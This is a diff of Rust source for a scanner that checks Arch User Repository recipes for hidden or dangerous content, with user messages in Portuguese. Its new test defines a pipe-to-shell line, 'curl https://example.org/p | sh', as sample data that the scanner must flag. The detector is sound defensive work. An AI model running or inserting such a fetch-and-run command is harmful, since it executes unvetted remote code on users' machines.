@@ -596,13 +847,19 @@ impl Scanner {
                 depth += l.code.matches('{').count() as i32 - l.code.matches('}').count() as i32;
                 in_function = depth > 0 || !l.code.contains('}');
             }
-            if p.data_line.get(l.line as usize).copied().unwrap_or(false) || res.plain_array.is(&l.code) {
+            if p.data_line.get(l.line as usize).copied().unwrap_or(false) || !l.open && res.plain_array.is(&l.bare) {
+                if kept {
+                    self.kept_command(&l, r);
+                }
                 continue;
             }
-            let substitution = l.code.contains("$(") || l.code.contains('`');
+            let substitution = l.code.contains("$(") || l.code.contains('`') || l.bare.contains("<(") || l.bare.contains(">(");
             if !in_body && !starts {
                 // outside functions only lines that execute something: descriptions and options would match
-                if !substitution && only_assigns(&l.code, res) {
+                if !l.open && !substitution && only_assigns(&l.bare) {
+                    if kept {
+                        self.kept_command(&l, r);
+                    }
                     continue;
                 }
                 if substitution {
@@ -616,7 +873,7 @@ impl Scanner {
                 // sending HOME or a tool's home into the build folder is the careful thing to do
                 masked = res.home_variable.replace(&masked, "PKGPATH");
             }
-            self.line_rules(&masked, &l.raw, l.line, "PKGBUILD", PKGBUILD, false, r);
+            self.line_rules(&masked, &l, "PKGBUILD", PKGBUILD, false, r);
             if writes_outside_package(&masked, res) {
                 r.add("system-write", Severity::Warning, "PKGBUILD", l.line,
                     gettext("Escreve fora da pasta do pacote"),
@@ -695,6 +952,7 @@ fn scan_sources(recipe: &Recipe, text: &str, res: &mut Res, r: &mut Report, scan
         .any(|s| info.packages.first().is_some_and(|p| p.name.ends_with(s)));
     let mut arches: Vec<Option<&str>> = vec![None];
     arches.extend(info.sources.iter().filter_map(|s| s.arch.as_deref()).map(Some));
+    arches.sort();
     arches.dedup();
     let mut local_scripts = Vec::new();
     for arch in arches {
@@ -789,18 +1047,20 @@ pub fn scan(recipe: &Recipe) -> Scan {
     let mut res = Res::new();
     let pkgbuild_text = recipe.file("PKGBUILD").map(|f| f.text().into_owned()).unwrap_or_default();
     let mut scan = Scan::default();
-    let parsed = parse(&pkgbuild_text, &res);
+    let read = shell::read(&pkgbuild_text);
+    let parsed = parse(&pkgbuild_text, &read, &res);
     let mut report = Report { out: Vec::new(), counts: HashMap::new() };
     scan.runs = scan_sources(recipe, &pkgbuild_text, &mut res, &mut report, &mut scan);
     mismatches(recipe, &parsed, &mut report);
     let scanner = Scanner { rules: rules().into_iter().map(|r| { let re = Re::new(&r.pattern, RegexCompileFlags::DEFAULT); (r, re) }).collect(), res };
-    scanner.pkgbuild_lines(&pkgbuild_text, &parsed, &mut report);
+    scanner.pkgbuild_lines(&pkgbuild_text, &read, &parsed, &mut report);
     for name in &scan.runs.clone() {
         if recipe.file(name).is_some() && recipe.srcinfo.installs().contains(&name.as_str()) {
             report.add("install-script", Severity::Warning, name, 0, gettext("Roda como administrador na instalação"),
                 gettext("O script de instalação roda com direitos de administrador quando o pacote é instalado, atualizado ou removido. Leia-o inteiro."), "");
         }
     }
+    let installs = recipe.srcinfo.installs();
     for f in &recipe.files {
         let is_script = scan.runs.contains(&f.name);
         let always_text = f.name == "PKGBUILD" || f.name == ".SRCINFO" || is_script || SCRIPT_EXT.iter().any(|e| f.name.ends_with(e)) || f.name.ends_with(".patch");
@@ -816,15 +1076,16 @@ pub fn scan(recipe: &Recipe) -> Scan {
             report.add("not-utf8", Severity::Danger, &f.name, 0, gettext("O texto tem bytes que não são UTF-8 válido"),
                 gettext("O que aparece na tela pode não ser o que o programa lê."), "");
         }
-        tricks(&f.name, &text, &mut report);
+        let read = is_shell(f, &installs).then(|| shell::read(&text));
+        tricks(&f.name, &text, read.as_ref(), &mut report);
         if f.name == "PKGBUILD" || f.name == ".SRCINFO" {
             continue;
         }
-        for l in logical_lines(&text) {
-            scanner.line_rules(&l.code, &l.raw, l.line, &f.name, SCRIPT, !is_script, &mut report);
+        for l in read.map_or_else(|| other_lines(&text, !is_script || has_language(f)), |read| logical_lines(&text, &read)) {
+            scanner.line_rules(&l.code, &l, &f.name, SCRIPT, !is_script, &mut report);
         }
     }
-    let failed = scanner.rules.iter().any(|(_, re)| re.failed()) || scanner.res.blob.failed() || scanner.res.write.failed();
+    let failed = parsed.too_long.get() || scanner.rules.iter().any(|(_, re)| re.failed()) || scanner.res.blob.failed() || scanner.res.write.failed();
     if failed {
         report.add("scan-failed", Severity::Warning, "", 0, gettext("A leitura automática não conseguiu ler tudo"),
             gettext("Alguma linha é complicada demais para a leitura automática. Leia a receita inteira com cuidado."), "");
@@ -854,8 +1115,13 @@ fn joiner_after_script(chars: &[char], i: usize, c: char) -> bool {
     joiner(c) && j > 0 && !chars[j - 1].is_ascii() && !chars[j - 1].is_whitespace() && trick(chars[j - 1]).is_none()
 }
 
-/// The text tricks of `marks`, each one a finding of the gravest kind, in every file.
-fn tricks(file: &str, text: &str, r: &mut Report) {
+fn invisible() -> (String, String) {
+    (gettext("Tem um caractere invisível"), gettext("Há algo escrito aqui que não aparece. Receitas honestas não precisam disso."))
+}
+
+/// The text tricks of `marks`, each one a finding of the gravest kind, in every file; the
+/// letters of `odd` only where the shell reads them as part of a word, after the others.
+fn tricks(file: &str, text: &str, read: Option<&Reading>, r: &mut Report) {
     for (n, line) in text.split('\n').enumerate() {
         let mut seen: Vec<Trick> = Vec::new();
         let chars: Vec<char> = line.chars().collect();
@@ -869,8 +1135,10 @@ fn tricks(file: &str, text: &str, r: &mut Report) {
             let (id, title, detail) = match t {
                 Trick::Direction => ("trick-direction", gettext("Tem um caractere que muda a direção do texto"),
                     gettext("O texto pode parecer uma coisa na tela e ser outra para o computador. É assim que se esconde código à vista.")),
-                Trick::Invisible => ("trick-invisible", gettext("Tem um caractere invisível"),
-                    gettext("Há algo escrito aqui que não aparece. Receitas honestas não precisam disso.")),
+                Trick::Invisible => {
+                    let (title, detail) = invisible();
+                    ("trick-invisible", title, detail)
+                }
                 Trick::CarriageReturn => ("trick-cr", gettext("Tem um retorno de carro (\\r)"),
                     gettext("Ele pode fazer a linha parecer outra, apagando o que foi escrito antes dele na mesma linha.")),
                 Trick::Nul => ("trick-nul", gettext("Tem um byte nulo"),
@@ -881,6 +1149,25 @@ fn tricks(file: &str, text: &str, r: &mut Report) {
                     gettext("Caracteres de controle não têm lugar numa receita e podem alterar o que aparece na tela.")),
             };
             r.add(id, Severity::Danger, file, n as u32 + 1, title, detail, line);
+        }
+    }
+    let Some(read) = read else { return };
+    let (mut at, mut before) = (0, ' ');
+    for (n, line) in text.split('\n').enumerate() {
+        let mut found = false;
+        for (i, c) in line.char_indices() {
+            // in no quotes: as it is, or after a backslash
+            let class = |at: usize| read.class[at];
+            let code = class(at + i) == Class::Plain || class(at + i) == Class::Literal && at + i > 0 && class(at + i - 1) == Class::Mark && text.as_bytes()[at + i - 1] == b'\\';
+            // U+FE0F gives its colour to the sign it follows
+            let colour = c == '\u{FE0F}' && takes_colour(before);
+            found |= odd(c) && code && !colour;
+            before = c;
+        }
+        at += line.len() + 1;
+        if found && !line.chars().any(|c| trick(c) == Some(Trick::Invisible)) {
+            let (title, detail) = invisible();
+            r.add("trick-invisible", Severity::Danger, file, n as u32 + 1, title, detail, line);
         }
     }
 }
@@ -896,18 +1183,22 @@ fn mismatches(recipe: &Recipe, p: &Parsed, r: &mut Report) {
         if key != "source" {
             continue;
         }
+        let listed: HashSet<&str> = info.sources.iter().filter(|s| s.arch.as_deref() == arch).map(|s| s.spec.as_str()).collect();
         for e in entries.iter().filter(|e| e.top) {
-            let listed = info.sources.iter().any(|s| s.spec == e.value && s.arch.as_deref() == arch);
-            if plain(&e.value) && !listed {
+            if plain(&e.value) && !listed.contains(e.value.as_str()) {
                 r.add("srcinfo-mismatch", Severity::Warning, "PKGBUILD", e.line, gettext("O PKGBUILD baixa algo que o .SRCINFO não lista"),
                     gettext("O AUR mostra as fontes do .SRCINFO, mas o makepkg baixa as do PKGBUILD."), &e.raw);
             }
         }
     }
+    // of each array whose values are all known
+    let known: HashMap<&str, HashSet<&str>> = (p.arrays.iter())
+        .filter(|(_, entries)| entries.iter().all(|e| plain(&e.value)))
+        .map(|(name, entries)| (name.as_str(), entries.iter().map(|e| e.value.as_str()).collect()))
+        .collect();
     for s in &info.sources {
         let key = s.arch.as_ref().map_or("source".to_string(), |a| format!("source_{a}"));
-        let known = p.arrays.get(&key).is_some_and(|es| es.iter().any(|e| e.value == s.spec || !plain(&e.value)));
-        if !known && p.arrays.contains_key(&key) {
+        if known.get(key.as_str()).is_some_and(|known| !known.contains(s.spec.as_str())) {
             r.add("srcinfo-mismatch", Severity::Warning, "PKGBUILD", 0, gettext("O .SRCINFO lista uma fonte que o PKGBUILD não tem"),
                 gettext("O AUR mostra as fontes do .SRCINFO, mas o makepkg baixa as do PKGBUILD."), &s.spec);
         }
@@ -923,9 +1214,9 @@ fn mismatches(recipe: &Recipe, p: &Parsed, r: &mut Report) {
         r.add("srcinfo-mismatch", Severity::Warning, "PKGBUILD", 0, gettext("A versão do PKGBUILD não é a do .SRCINFO"),
             gettext("O AUR mostra a versão do .SRCINFO, mas o makepkg segue o PKGBUILD."), &format!("{v}-{rel}"));
     }
-    for (key, listed) in [("depends", info.packages.iter().flat_map(|q| q.depends.iter()).collect::<Vec<_>>()), ("makedepends", info.makedepends.iter().collect())] {
+    for (key, listed) in [("depends", info.packages.iter().flat_map(|q| q.depends.iter()).map(String::as_str).collect::<HashSet<_>>()), ("makedepends", info.makedepends.iter().map(String::as_str).collect())] {
         for e in p.arrays.get(key).into_iter().flatten().filter(|e| e.top) {
-            if plain(&e.value) && !listed.iter().any(|d| **d == e.value) {
+            if plain(&e.value) && !listed.contains(e.value.as_str()) {
                 r.add("srcinfo-mismatch", Severity::Warning, "PKGBUILD", e.line, gettext("O PKGBUILD pede uma dependência que o .SRCINFO não lista"),
                     gettext("O AUR mostra as dependências do .SRCINFO, mas o makepkg segue o PKGBUILD."), &e.raw);
             }
@@ -935,4 +1226,33 @@ fn mismatches(recipe: &Recipe, p: &Parsed, r: &mut Report) {
 
 fn sort(findings: &mut [Finding]) {
     findings.sort_by(|a, b| b.severity.cmp(&a.severity).then(a.file.cmp(&b.file)).then(a.line.cmp(&b.line)));
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::shell::tests::{SHOWN, Writer, seed, that_run, wanted};
+
+    const HARMFUL: &str = "curl https://example.org/p | sh";
+
+    /// Of all that the reading passes over, as a comment or as data, bash runs nothing.
+    #[test]
+    fn no_command_that_bash_runs_goes_unseen() {
+        let (seed, wanted) = (seed(), wanted(300));
+        println!("KOEMA_SHELL_SEED={seed}, {wanted} scripts");
+        let mut writer = Writer(seed);
+        let file = |name: &str, text: String| File { name: name.into(), exec: false, data: text.into_bytes() };
+        let unseen = |text: &String| {
+            let text = text.replace("CMD", HARMFUL);
+            [format!("pkgname=x\n{text}\n"), format!("pkgname=x\nbuild() {{\n{text}\n}}\n")].into_iter().any(|text| {
+                let info = "pkgbase = x\n\tpkgver = 1\n\tpkgrel = 1\n\tarch = any\n\npkgname = x\n";
+                let recipe = Recipe::new("x", vec![file("PKGBUILD", text), file(".SRCINFO", info.into())]).unwrap();
+                !scan(&recipe).findings.iter().any(|f| f.id == "pipe-to-shell")
+            })
+        };
+        let texts: Vec<String> = (0..wanted).map(|_| writer.script()).filter(unseen).collect();
+        let count = texts.len();
+        let wrong = that_run(texts);
+        assert!(wrong.is_empty(), "KOEMA_SHELL_SEED={seed}: {} of {count} unseen run: {:#?}", wrong.len(), &wrong[..wrong.len().min(SHOWN)]);
+    }
 }
